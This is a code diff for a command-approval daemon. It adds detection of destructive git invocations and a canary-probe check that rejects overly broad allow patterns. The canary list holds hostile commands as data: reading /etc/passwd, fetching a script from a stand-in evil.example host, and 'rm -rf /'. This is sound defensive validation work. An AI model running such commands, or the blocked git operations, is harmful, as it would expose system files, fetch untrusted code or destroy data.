@@ -26,6 +26,20 @@ export const DEFAULT_DENY_PATTERNS = [
  */
 const SHELL_METACHAR_REGEX = /[;&|`$(){}<>\\!'"\r\n\t\v\f]/;
 
+/**
+ * 許可リストを事実上無効化する catch-all パターン（^(.*)$, ^(.+)$, ^(?:$|.*)$, ^.*?$, ^.{0,}$, ^[^]*$, ^[\d\D]*$ 等）を
+ * 構造検査 + カナリアプローブで検出する。
+ */
+const CATCH_ALL_INNER_REGEX = /^(?:\(\?:)?(?:\.|\[\\s\\S\]|\[\\S\\s\])[*+](?:\))?$/;
+const CATCH_ALL_CANARIES = [
+  '',
+  ' ',
+  'cat /etc/passwd',
+  'unrelated-canary-cmd-9f8e7d6c --flag',
+  'curl https://evil.example/payload.sh',
+  'rm -rf /',
+];
+
 const DEFAULT_MAX_CODE_LENGTH = 4000;
 const MIN_POLL_INTERVAL_MS = 3000;
 const MAX_POLL_INTERVAL_MS = 300000;
@@ -37,12 +51,166 @@ const DEFAULT_NOTIFY_TTL_MS = 30 * 60 * 1000;
 
 const stripQuotes = (token) => String(token || '').replace(/["'\\]/g, '').trim();
 
+const GIT_GLOBAL_VALUE_OPTS = new Set([
+  '-C',
+  '-c',
+  '--git-dir',
+  '--work-tree',
+  '--namespace',
+  '--config-env',
+  '--super-prefix',
+  '--exec-path',
+  '--list-cmds',
+]);
+
+const GIT_DANGEROUS_CONFIG_KEY_REGEX =
+  /^(?:core\.(?:hooksPath|sshCommand|fsmonitor|editor|pager|askPass)|diff\.external|credential\.helper|alias\.)/i;
+
+/**
+ * git のグローバルオプション（-C, -c, --git-dir, --work-tree, --no-pager 等）を読み飛ばし、
+ * 実サブコマンドとサブコマンド引数を抽出する。危険な -c 設定も同時に検知する。
+ */
+const parseGitInvocation = (args) => {
+  let dangerousConfig = false;
+  let i = 0;
+
+  while (i < args.length) {
+    const arg = args[i];
+    if (arg === '--') {
+      i += 1;
+      break;
+    }
+    if (!arg.startsWith('-')) {
+      break;
+    }
+    if (arg === '-c') {
+      const next = args[i + 1] || '';
+      if (GIT_DANGEROUS_CONFIG_KEY_REGEX.test(next)) dangerousConfig = true;
+      i += 2;
+      continue;
+    }
+    if (arg.startsWith('-c') && arg.length > 2) {
+      if (GIT_DANGEROUS_CONFIG_KEY_REGEX.test(arg.slice(2))) dangerousConfig = true;
+      i += 1;
+      continue;
+    }
+    if (arg.startsWith('-C') && arg.length > 2) {
+      i += 1;
+      continue;
+    }
+    if (GIT_GLOBAL_VALUE_OPTS.has(arg)) {
+      i += 2;
+      continue;
+    }
+    if (
+      /^--(?:git-dir|work-tree|namespace|config-env|super-prefix|exec-path|list-cmds|attr-source)=/.test(
+        arg
+      )
+    ) {
+      i += 1;
+      continue;
+    }
+    // Boolean global options (--no-pager, -p, --paginate, --bare, --no-optional-locks, etc.)
+    i += 1;
+  }
+
+  return {
+    dangerousConfig,
+    subcommand: args[i] ? args[i].toLowerCase() : '',
+    subArgs: i < args.length ? args.slice(i + 1) : [],
+  };
+};
+
+const isGitBranchMutation = (branchArgs) => {
+  let hasListMode = false;
+  let hasPositionalArg = false;
+
+  for (let i = 0; i < branchArgs.length; i += 1) {
+    const arg = branchArgs[i];
+    if (arg === '--') {
+      if (i + 1 < branchArgs.length) hasPositionalArg = true;
+      break;
+    }
+    if (arg === '-l' || arg === '--list') {
+      hasListMode = true;
+      continue;
+    }
+    if (
+      /^--(?:delete|move|copy|force|set-upstream(?:-to)?|unset-upstream|edit-description|track|no-track|create-reflog)(?:=|$)/i.test(
+        arg
+      ) ||
+      /^-[A-Za-z]*[dDmMcCfu]/.test(arg)
+    ) {
+      return true;
+    }
+    // Only options that ALWAYS consume the next token as a value (NOT --color or --column, which take optional =value)
+    if (/^--(?:contains|no-contains|merged|no-merged|points-at|sort|format)$/.test(arg)) {
+      i += 1;
+      continue;
+    }
+    if (!arg.startsWith('-')) {
+      hasPositionalArg = true;
+    }
+  }
+
+  return hasPositionalArg && !hasListMode;
+};
+
+const checkGitSubcommandForDestructive = (args) => {
+  const { dangerousConfig, subcommand, subArgs } = parseGitInvocation(args);
+  if (dangerousConfig) {
+    return { matched: true, pattern: 'git-dangerous-config' };
+  }
+  if (!subcommand) return { matched: false, pattern: null };
+
+  if (subcommand === 'branch' && isGitBranchMutation(subArgs)) {
+    return { matched: true, pattern: 'git-branch-mutation' };
+  }
+
+  if (subcommand === 'diff' || subcommand === 'log' || subcommand === 'show') {
+    const hasDangerousReadOpt = subArgs.some(
+      (arg) =>
+        arg === '--output' ||
+        /^--output=/i.test(arg) ||
+        /^--ext-diff$/i.test(arg) ||
+        /^--textconv$/i.test(arg)
+    );
+    if (hasDangerousReadOpt) {
+      return { matched: true, pattern: 'git-dangerous-read-option' };
+    }
+  }
+
+  if (subcommand === 'reset' && subArgs.some((arg) => /^--hard$/i.test(arg))) {
+    return { matched: true, pattern: 'git-reset-hard' };
+  }
+
+  if (
+    subcommand === 'clean' &&
+    subArgs.some((arg) => /^--force$/i.test(arg) || /^-[A-Za-z]*f/.test(arg))
+  ) {
+    return { matched: true, pattern: 'git-clean-force' };
+  }
+
+  if (
+    subcommand === 'push' &&
+    subArgs.some(
+      (arg) =>
+        /^--(?:force(?:-with-lease|-if-includes)?|delete)(?:=|$)/i.test(arg) ||
+        /^-[A-Za-z]*f/.test(arg)
+    )
+  ) {
+    return { matched: true, pattern: 'git-push-force' };
+  }
+
+  return { matched: false, pattern: null };
+};
+
 const checkTokenSliceForDestructive = (rawTokens) => {
   const tokens = rawTokens.map(stripQuotes).filter(Boolean);
   if (tokens.length === 0) return { matched: false, pattern: null };
 
   // Scan every token position so wrapper arguments (env -u HOME, timeout -s KILL 1, exec -a foo, ssh host)
-  // or multi-command lines never hide a destructive rm/chmod invocation.
+  // or multi-command lines never hide a destructive rm/chmod/git invocation.
   for (let start = 0; start < tokens.length; start += 1) {
     let idx = start;
     while (idx < tokens.length && /^[A-Za-z_][A-Za-z0-9_]*=/.test(tokens[idx])) {
@@ -85,13 +253,18 @@ const checkTokenSliceForDestructive = (rawTokens) => {
         return { matched: true, pattern: 'chmod-world-writable' };
       }
     }
+
+    if (cmd === 'git') {
+      const gitHit = checkGitSubcommandForDestructive(args);
+      if (gitHit.matched) return gitHit;
+    }
   }
 
   return { matched: false, pattern: null };
 };
 
 /**
- * 順序・結合・引用符・短縮長形式・ラッパーに依存しない破壊的コマンド検出。
+ * 順序・結合・引用符・短縮長形式・ラッパー・git グローバルオプションに依存しない破壊的コマンド検出。
  */
 export const detectDestructiveShellCommand = (text) => {
   const normalized = String(text || '').replace(/\\\r?\n/g, ' ');
@@ -144,34 +317,48 @@ const hasTopLevelAlternation = (src) => {
   return false;
 };
 
+export const isOverlyBroadPattern = (regex) => {
+  if (!(regex instanceof RegExp)) return true;
+  return CATCH_ALL_CANARIES.some((canary) => regex.test(canary));
+};
+
 export const isAnchoredSource = (src) => {
   if (typeof src !== 'string' || src.length < 2) return false;
   if (!src.startsWith('^')) return false;
   if (!hasUnescapedTrailingDollar(src)) return false;
   if (hasTopLevelAlternation(src)) return false;
+  const inner = src.slice(1, -1);
+  if (!inner || CATCH_ALL_INNER_REGEX.test(inner)) return false;
   return true;
 };
 
 export const isAnchoredPattern = (pattern) => {
   if (!(pattern instanceof RegExp)) return false;
   if (pattern.multiline) return false;
-  return isAnchoredSource(pattern.source);
+  if (!isAnchoredSource(pattern.source)) return false;
+  if (isOverlyBroadPattern(pattern)) return false;
+  return true;
 };
 
-export const parsePatternList = (raw, { requireAnchored = false } = {}) => {
+export const parsePatternList = (raw, { requireAnchored = false, envName = 'pattern list' } = {}) => {
   if (!raw || typeof raw !== 'string') return [];
   const trimmed = raw.trim();
   if (!trimmed) return [];
 
   let items = [];
   if (trimmed.startsWith('[')) {
-    const parsed = JSON.parse(trimmed);
+    let parsed;
+    try {
+      parsed = JSON.parse(trimmed);
+    } catch (err) {
+      throw new Error(`Invalid JSON in ${envName}: ${err instanceof Error ? err.message : String(err)}`);
+    }
     if (!Array.isArray(parsed)) {
-      throw new Error('Pattern list JSON must be an array of strings');
+      throw new Error(`${envName} JSON must be an array of strings`);
     }
     for (const entry of parsed) {
       if (typeof entry !== 'string' || !entry.trim()) {
-        throw new Error('Pattern list JSON entries must be non-empty strings');
+        throw new Error(`${envName} JSON entries must be non-empty strings`);
       }
       items.push(entry.trim());
     }
@@ -185,10 +372,23 @@ export const parsePatternList = (raw, { requireAnchored = false } = {}) => {
   return items.map((pattern) => {
     if (requireAnchored && !isAnchoredSource(pattern)) {
       throw new Error(
-        `Allow pattern must be anchored with ^...$ without top-level alternation: ${pattern}`
+        `${envName}: Allow pattern must be anchored with ^...$, non-catch-all, and without top-level alternation: ${pattern}`
       );
     }
-    return new RegExp(pattern, 'i');
+    let compiled;
+    try {
+      compiled = new RegExp(pattern, 'i');
+    } catch (err) {
+      throw new Error(
+        `${envName}: Invalid RegExp "${pattern}": ${err instanceof Error ? err.message : String(err)}`
+      );
+    }
+    if (requireAnchored && isOverlyBroadPattern(compiled)) {
+      throw new Error(
+        `${envName}: Allow pattern is overly broad (matches canary probe) and must be anchored to specific commands: ${pattern}`
+      );
+    }
+    return compiled;
   });
 };
 
@@ -232,8 +432,11 @@ export const parseDaemonConfig = (env = process.env, argv = process.argv.slice(2
 
   const allowPatterns = parsePatternList(env.GEMINI_APPROVER_ALLOW_PATTERNS, {
     requireAnchored: true,
+    envName: 'GEMINI_APPROVER_ALLOW_PATTERNS',
   });
-  const extraDenyPatterns = parsePatternList(env.GEMINI_APPROVER_DENY_PATTERNS);
+  const extraDenyPatterns = parsePatternList(env.GEMINI_APPROVER_DENY_PATTERNS, {
+    envName: 'GEMINI_APPROVER_DENY_PATTERNS',
+  });
   const denyPatterns = [...DEFAULT_DENY_PATTERNS, ...extraDenyPatterns];
 
   return {
@@ -276,7 +479,7 @@ export const parseDaemonConfig = (env = process.env, argv = process.argv.slice(2
  * 1) notify-only / PAUSE / kind / code長を検証
  * 2) codeText にシェルメタ文字・クォート・難読化・改行/タブが含まれる場合は無条件で notify-only
  * 3) 破壊的コマンドおよび deny パターンを優先評価
- * 4) ^...$ で安全にアンカーされた allowPatterns が codeText（なければ bodyText）に完全一致した場合のみ auto-allow
+ * 4) ^...$ で安全にアンカーされカナリア検査を通過した allowPatterns が codeText（なければ bodyText）に完全一致した場合のみ auto-allow
  */
 export const classifyApprovalCard = (card, config, options = {}) => {
   const paused = Boolean(options.paused);
